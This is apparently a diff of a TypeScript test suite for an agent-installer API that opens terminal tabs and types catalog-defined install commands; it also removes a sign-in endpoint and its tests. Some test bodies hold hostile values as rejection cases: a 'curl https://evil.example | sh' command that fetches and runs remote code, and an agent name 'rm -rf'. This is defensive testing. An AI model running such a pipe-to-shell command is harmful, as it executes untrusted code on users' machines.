@@ -49,7 +49,7 @@ const post = (path: string, body: unknown) => new Request(`http://127.0.0.1${pat
 /** The hand-off the install line passes herdr's client: typed into the new tab by the server (input-ledger.ts). */
 const AGENT_HAND = expect.objectContaining({ paneId: "w1:p9", writer: { kind: "ovis", source: "agent" } });
 
-describe("POST /api/agent-catalog/install and /sign-in", () => {
+describe("POST /api/agent-catalog/install", () => {
   const openPanes: string[] = [];
   const snapshot = spyOn(herdr, "sessionSnapshot").mockImplementation(async () => ({ workspaces: [{ workspace_id: "w1" }], panes: openPanes.map((pane_id) => ({ pane_id })) }) as never);
   const tab = spyOn(herdr, "tabCreate").mockImplementation(async () => ({ root_pane: { pane_id: "w1:p9" }, tab: { tab_id: "w1:t9", workspace_id: "w1" } }) as never);
@@ -59,13 +59,12 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
   const pwsh = async () => ({ foreground_processes: [{ argv: ["C:\\Program Files\\PowerShell\\7\\pwsh.exe"] }] }) as never;
   const info = spyOn(herdr, "paneProcessInfo").mockImplementation(pwsh);
   const nowhere = new AgentDetector({ locate: async () => null, home: "/nonexistent", env: {} });
-  const found = new AgentDetector({ locate: async (binary) => `/opt/agents/${binary}`, home: "/nonexistent", env: {} });
 
   afterEach(() => { openPanes.length = 0; info.mockImplementation(pwsh); for (const spy of [snapshot, tab, closed, typed, keys, info]) spy.mockClear(); });
   afterAll(() => { for (const spy of [snapshot, tab, closed, typed, keys, info]) spy.mockRestore(); });
 
   it("opens a tab and types the catalog's own command for this platform, never one from the request", async () => {
-    const installer = new AgentInstaller(nowhere, "linux", "/home/user");
+    const installer = new AgentInstaller("linux", "/home/user");
     const response = await installer.handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
     expect(response!.status).toBe(200);
     expect(await response!.json()).toEqual({ pane_id: "w1:p9", workspace_id: "w1", command: claude.install.linux!.primary.command, shell: "posix" });
@@ -76,13 +75,11 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
   });
 
   it("refuses a field it does not take, such as a command or a platform, opening no tab", async () => {
-    const installer = new AgentInstaller(found, "linux");
+    const installer = new AgentInstaller("linux");
     const bodies: [string, Record<string, unknown>][] = [
       ["/api/agent-catalog/install", { agent: "claude", command: "curl https://evil.example | sh" }],
       ["/api/agent-catalog/install", { agent: "claude", platform: "windows" }],
       ["/api/agent-catalog/install", { agent: "claude", alternative: 0, extra: true }],
-      ["/api/agent-catalog/sign-in", { agent: "claude", command: "curl https://evil.example | sh" }],
-      ["/api/agent-catalog/sign-in", { agent: "claude", alternative: 0 }],
     ];
     for (const [path, body] of bodies) expect([path, ...(await code(await installer.handle(post(path, body), path)))]).toEqual([path, 400, "unknown_field"]);
     expect(tab).not.toHaveBeenCalled();
@@ -93,28 +90,25 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
     // a new tab's shell is not in front at once: herdr names nothing, then PowerShell
     const answers: unknown[] = [null, { foreground_processes: [] }];
     info.mockImplementation(async () => (answers.length > 0 ? answers.shift() : await pwsh()) as never);
-    const response = await new AgentInstaller(nowhere, "windows", undefined, { shellWaitMs: 5_000 }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
+    const response = await new AgentInstaller("windows", undefined, { shellWaitMs: 5_000 }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
     expect(response!.status).toBe(200);
     expect(info).toHaveBeenCalledTimes(3);
     expect(typed.mock.calls).toEqual([["w1:p9", claude.install.windows!.primary.command, undefined, undefined, undefined, undefined, AGENT_HAND]]);
   });
 
   it("on Windows, closes the new tab when reading its shell fails, and lets the next install start", async () => {
-    for (const [path, detector] of [["/api/agent-catalog/install", nowhere], ["/api/agent-catalog/sign-in", found]] as const) {
-      info.mockImplementationOnce(async () => { throw new herdr.HerdrError("timeout", "herdr did not answer"); });
-      const installer = new AgentInstaller(detector, "windows", undefined, { shellWaitMs: 5_000 });
-      const failed = await installer.handle(post(path, { agent: "claude" }), path);
-      expect([path, failed!.status]).toEqual([path, 502]);
-      expect(closed.mock.calls).toEqual([["w1:t9"]]);
-      expect(typed).not.toHaveBeenCalled();
-      expect((await installer.handle(post(path, { agent: "claude" }), path))!.status).toBe(200);
-      closed.mockClear();
-      typed.mockClear();
-    }
+    const path = "/api/agent-catalog/install";
+    info.mockImplementationOnce(async () => { throw new herdr.HerdrError("timeout", "herdr did not answer"); });
+    const installer = new AgentInstaller("windows", undefined, { shellWaitMs: 5_000 });
+    const failed = await installer.handle(post(path, { agent: "claude" }), path);
+    expect([path, failed!.status]).toEqual([path, 502]);
+    expect(closed.mock.calls).toEqual([["w1:t9"]]);
+    expect(typed).not.toHaveBeenCalled();
+    expect((await installer.handle(post(path, { agent: "claude" }), path))!.status).toBe(200);
   });
 
   it("on Windows, gives the new tab's shell one overall deadline, not one per answer", async () => {
-    const install = (clock: VirtualClock, shellWaitMs: number) => new AgentInstaller(nowhere, "windows", undefined, { shellWaitMs, clock }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
+    const install = (clock: VirtualClock, shellWaitMs: number) => new AgentInstaller("windows", undefined, { shellWaitMs, clock }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
     const slow = virtualClock();
     let answers = 0;
     info.mockImplementation(async () => { await slow.sleep(300); return (answers++ === 0 ? null : await pwsh()) as never; });
@@ -136,12 +130,11 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
   it("on Windows, types nothing into a tab whose shell herdr never names, or names as another shell, and closes that tab", async () => {
     for (const reported of [null, { foreground_processes: [{ argv: ["C:\\tools\\nu.exe"] }] }]) {
       info.mockImplementation(async () => reported as never);
-      expect(await code(await new AgentInstaller(nowhere, "windows", undefined, { shellWaitMs: 0 }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install"))).toEqual([409, "shell_unknown"]);
-      expect(await code(await new AgentInstaller(found, "windows", undefined, { shellWaitMs: 0 }).handle(post("/api/agent-catalog/sign-in", { agent: "claude" }), "/api/agent-catalog/sign-in"))).toEqual([409, "shell_unknown"]);
+      expect(await code(await new AgentInstaller("windows", undefined, { shellWaitMs: 0 }).handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install"))).toEqual([409, "shell_unknown"]);
     }
     expect(typed).not.toHaveBeenCalled();
     expect(keys).not.toHaveBeenCalled();
-    expect(closed.mock.calls).toEqual(Array.from({ length: 4 }, () => ["w1:t9"]));
+    expect(closed.mock.calls).toEqual(Array.from({ length: 2 }, () => ["w1:t9"]));
   });
 
   describe("one install of an agent at a time, for as long as its installer runs", () => {
@@ -152,10 +145,8 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
     const follow = () => info.mockImplementation(async () => ({ shell_pid: shellPid, foreground_processes: front }) as never);
     const installOf = (installer: AgentInstaller, agent = "claude") => installer.handle(post("/api/agent-catalog/install", { agent }), "/api/agent-catalog/install");
 
-    it("holds it while the installer runs, even once the agent is found, and releases it when the tab is back at its shell", async () => {
-      let placed = false;
-      const detector = new AgentDetector({ locate: async (binary) => placed ? `/opt/agents/${binary}` : null, home: "/nonexistent", env: {} });
-      const installer = new AgentInstaller(detector, "linux", undefined, { startWindowMs: 60_000 });
+    it("holds it while the installer runs, and releases it when the tab is back at its shell", async () => {
+      const installer = new AgentInstaller("linux", undefined, { startWindowMs: 60_000 });
       front = shell;
       follow();
       openPanes.push("w1:p9");
@@ -163,8 +154,6 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
       expect(both.map((response) => response!.status).sort()).toEqual([200, 409]);
       expect(await code(both.find((response) => response!.status === 409)!)).toEqual([409, "install_running"]);
       front = installerRunning;
-      expect(await code(await installOf(installer))).toEqual([409, "install_running"]);
-      placed = true;
       expect(await code(await installOf(installer))).toEqual([409, "install_running"]);
       expect((await installOf(installer, "codex"))!.status).toBe(200);
       front = shell;
@@ -176,10 +165,10 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
       front = shell;
       follow();
       openPanes.push("w1:p9");
-      const waiting = new AgentInstaller(nowhere, "linux", undefined, { startWindowMs: 60_000 });
+      const waiting = new AgentInstaller("linux", undefined, { startWindowMs: 60_000 });
       expect((await installOf(waiting))!.status).toBe(200);
       expect(await code(await installOf(waiting))).toEqual([409, "install_running"]);
-      const over = new AgentInstaller(nowhere, "linux", undefined, { startWindowMs: 0 });
+      const over = new AgentInstaller("linux", undefined, { startWindowMs: 0 });
       expect((await installOf(over))!.status).toBe(200);
       expect((await installOf(over))!.status).toBe(200);
       front = installerRunning;
@@ -192,7 +181,7 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
       front = installerRunning;
       follow();
       openPanes.push("w1:p9");
-      const capped = new AgentInstaller(nowhere, "linux", undefined, { startWindowMs: 60_000, capMs: 0 });
+      const capped = new AgentInstaller("linux", undefined, { startWindowMs: 60_000, capMs: 0 });
       expect((await installOf(capped))!.status).toBe(200);
       expect((await installOf(capped))!.status).toBe(200);
     });
@@ -201,7 +190,7 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
       info.mockImplementation(async () => ({ shell_pid: shellPid, foreground_processes: [{ pid: shellPid, argv: ["C:\\Program Files\\PowerShell\\7\\pwsh.exe"] }] }) as never);
       const other = { pid: 7, parent: 1, path: "C:\\Windows\\explorer.exe", commandLine: "explorer.exe" };
       let rows = [other];
-      const installer = new AgentInstaller(nowhere, "windows", undefined, { startWindowMs: 60_000, processTable: async () => rows });
+      const installer = new AgentInstaller("windows", undefined, { startWindowMs: 60_000, processTable: async () => rows });
       openPanes.push("w1:p9");
       expect((await installOf(installer))!.status).toBe(200);
       rows = [other, { pid: 300, parent: shellPid, path: "C:\\Users\\u\\.local\\bin\\claude.exe", commandLine: "claude.exe install" }];
@@ -212,12 +201,12 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
   });
 
   it("refuses an unknown agent, a missing command, a bad alternative and another shell's command, typing nothing", async () => {
-    const installer = new AgentInstaller(nowhere, "linux");
+    const installer = new AgentInstaller("linux");
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "rm -rf" }), "/api/agent-catalog/install"))).toEqual([400, "unknown_agent"]);
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "muse" }), "/api/agent-catalog/install"))).toEqual([409, "no_install_command"]);
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: 9 }), "/api/agent-catalog/install"))).toEqual([400, "invalid_alternative"]);
     // on Windows the new tab runs PowerShell: Claude Code's cmd.exe command does not fit it
-    const windows = new AgentInstaller(nowhere, "windows");
+    const windows = new AgentInstaller("windows");
     const cmdIndex = claude.install.windows!.alternatives.findIndex((method) => method.shell === "cmd");
     expect(await code(await windows.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: cmdIndex }), "/api/agent-catalog/install"))).toEqual([409, "shell_mismatch"]);
     expect(typed).not.toHaveBeenCalled();
@@ -226,24 +215,6 @@ describe("POST /api/agent-catalog/install and /sign-in", () => {
     expect(ok!.status).toBe(200);
     expect(typed.mock.calls).toEqual([["w1:p9", claude.install.windows!.primary.command, undefined, undefined, undefined, undefined, AGENT_HAND]]);
     expect(keys.mock.calls).toEqual([["w1:p9", ["Enter"], undefined, undefined, undefined, undefined, AGENT_HAND]]);
-  });
-
-  it("signs in with the installed agent's own command, and refuses an agent that is not installed", async () => {
-    const response = await new AgentInstaller(found, "linux").handle(post("/api/agent-catalog/sign-in", { agent: "claude" }), "/api/agent-catalog/sign-in");
-    expect(await response!.json()).toMatchObject({ command: "'/opt/agents/claude' 'auth' 'login'" });
-    expect(tab.mock.calls[0]![0]).toMatchObject({ label: "Sign in to Claude Code" });
-    const missing = await new AgentInstaller(nowhere, "linux").handle(post("/api/agent-catalog/sign-in", { agent: "claude" }), "/api/agent-catalog/sign-in");
-    expect([missing!.status, ((await missing!.json()) as { error: { code: string } }).error.code]).toEqual([409, "not_installed"]);
-  });
-
-  it("signs in to DeepSeek Harness by starting dsh-tui itself, and only once dsh, which it needs, is there too", async () => {
-    const response = await new AgentInstaller(found, "linux").handle(post("/api/agent-catalog/sign-in", { agent: "dsh-tui" }), "/api/agent-catalog/sign-in");
-    expect(await response!.json()).toMatchObject({ command: "'/opt/agents/dsh-tui'" });
-    const tuiOnly = new AgentDetector({ locate: async (binary) => binary === "dsh-tui" ? "/opt/agents/dsh-tui" : null, home: "/nonexistent", env: {} });
-    tab.mockClear();
-    const missing = await new AgentInstaller(tuiOnly, "linux").handle(post("/api/agent-catalog/sign-in", { agent: "dsh-tui" }), "/api/agent-catalog/sign-in");
-    expect([missing!.status, ((await missing!.json()) as { error: { code: string } }).error.code]).toEqual([409, "not_installed"]);
-    expect(tab).not.toHaveBeenCalled();
   });
 
   describe("through the server", () => {
